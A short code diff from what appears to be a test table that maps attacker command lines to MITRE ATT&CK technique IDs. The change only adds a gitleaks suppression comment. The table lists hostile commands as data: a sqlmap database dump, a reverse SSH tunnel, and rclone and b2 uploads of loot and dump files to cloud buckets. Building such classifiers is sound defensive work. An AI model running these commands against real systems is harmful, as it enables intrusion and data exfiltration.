@@ -50,7 +50,7 @@ def _technique(qualified: str, evidence: str) -> str | None:
         ("nmap -sV -p- 10.0.0.5", "T1046"),
         ("httpx -l subdomains.txt -title", "T1046"),
         ("nuclei -l hosts.txt -t cves/", "T1595.002"),
-        ("sqlmap -u 'https://target.example/item?id=1' --dump", "T1190"),
+        ("sqlmap -u 'https://target.example/item?id=1' --dump", "T1190"),  # gitleaks:allow
         ("ssh -N -R 9000:localhost:22 user@jump.example", "T1572"),
         ("rclone copy ./loot b2:bucket/dir", "T1567.002"),
         ("b2 upload-file bucket dump.sql dump.sql", "T1567.002"),
